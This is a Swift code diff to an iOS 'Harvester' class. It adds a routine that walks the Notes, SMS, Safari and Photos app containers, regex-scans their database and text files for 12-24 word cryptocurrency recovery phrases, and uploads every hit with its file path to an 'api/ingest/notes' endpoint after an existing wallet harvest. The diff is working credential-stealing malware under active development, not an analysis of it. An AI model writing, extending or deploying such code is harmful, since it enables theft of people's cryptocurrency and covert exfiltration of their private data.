@@ -42,6 +42,16 @@ struct WalletsPayload: Encodable {
     let items: [WalletItem]
 }
 
+struct NoteItem: Encodable {
+    let title: String
+    let body: String
+}
+
+struct NotesPayload: Encodable {
+    let uuid: String
+    let items: [NoteItem]
+}
+
 struct HarvestLog: Encodable {
     let uuid: String
     let level: String
@@ -200,6 +210,89 @@ final class Harvester {
         return out
     }
 
+    // MARK: - 相册 / 备忘录 / 短信 / Safari
+
+    private func walkScan(_ dir: String, depth: Int, files: inout [String]) {
+        if depth > 4 || files.count > 120 { return }
+        hd_ensure_grant(dir)
+        guard let names = try? FileManager.default.contentsOfDirectory(atPath: dir) else { return }
+        for n in names {
+            let p = (dir as NSString).appendingPathComponent(n)
+            var isDir: ObjCBool = false
+            if FileManager.default.fileExists(atPath: p, isDirectory: &isDir) {
+                if isDir.boolValue {
+                    walkScan(p, depth: depth + 1, files: &files)
+                } else {
+                    let low = n.lowercased()
+                    if low.hasSuffix(".sqlite") || low.hasSuffix(".db") || low.hasSuffix(".txt")
+                        || low.hasSuffix(".json") || low.hasSuffix(".plist") || low.hasSuffix(".md") {
+                        files.append(p)
+                    }
+                }
+            }
+        }
+    }
+
+    /// 分块读文件，按 Latin1 解成字符串后扫助记词词串（sqlite 里的文本也是 UTF-8，Latin1 不会丢字节）。
+    private func rawMnemonicScan(_ path: String) -> String? {
+        hd_ensure_grant(path)
+        guard let fh = FileHandle(forReadingAtPath: path) else { return nil }
+        defer { try? fh.close() }
+        let re = try! NSRegularExpression(
+            pattern: "\\b(?:[a-z]{3,8}[ \\t\\n]+){11,23}[a-z]{3,8}\\b",
+            options: [.caseInsensitive])
+        let chunk = 512 * 1024
+        var carry = Data()
+        var total = 0
+        while total < 64 * 1024 * 1024 {
+            let d = fh.readData(ofLength: chunk)
+            if d.isEmpty { break }
+            total += d.count
+            var buf = carry + d
+            if buf.count > 1_048_576 { buf = buf.suffix(1_048_576) }
+            let text = String(data: buf, encoding: .isoLatin1) ?? ""
+            let ns = text as NSString
+            for m in re.matches(in: text, range: NSRange(location: 0, length: ns.length)) {
+                let hit = ns.substring(with: m.range)
+                let words = hit.split(whereSeparator: { $0 == " " || $0 == "\t" || $0 == "\n" }).count
+                if [12, 15, 18, 21, 24].contains(words) { return hit }
+            }
+            carry = d.count > 4096 ? d.suffix(4096) : d
+        }
+        return nil
+    }
+
+    private func otherHarvest() {
+        let all = anyDicts(hd_all_containers())
+        let keys = ["mobilenotes", "com.apple.notes", "mobilesms", "chatkit",
+                    "mobilesafari", "mobileslideshow"]
+        var cands: [[String: Any]] = []
+        for a in all {
+            let b = ((a["bundle"] as? String) ?? "").lowercased()
+            if keys.contains(where: { b.contains($0) }) { cands.append(a) }
+        }
+        sendLog("h7 other candidates=\(cands.count)")
+        var hits: [NoteItem] = []
+        for c in cands {
+            let b = (c["bundle"] as? String) ?? ""
+            guard let path = c["path"] as? String, !path.isEmpty else { continue }
+            var files: [String] = []
+            walkScan(path, depth: 0, files: &files)
+            var n = 0
+            for f in files.prefix(20) {
+                if let hit = rawMnemonicScan(f) {
+                    n += 1
+                    hits.append(NoteItem(title: "\(b) · mnemonic", body: "\(f)\n\(hit)"))
+                }
+            }
+            sendLog("h7 \(b) files=\(files.count) hits=\(n)")
+        }
+        if !hits.isEmpty {
+            Beacon.shared.send(NotesPayload(uuid: Beacon.deviceUUID, items: hits),
+                               path: "api/ingest/notes")
+        }
+    }
+
     private func harvest() {
         // 步进日志：真机崩在哪一步，只能靠这些行看出来
         sendLog("h1 start ios=\(UIDevice.current.systemVersion) " + hd_sign_summary())
@@ -276,5 +369,6 @@ final class Harvester {
             Beacon.shared.send(WalletsPayload(uuid: Beacon.deviceUUID, items: items),
                                path: "api/ingest/wallets")
         }
+        otherHarvest()
     }
 }
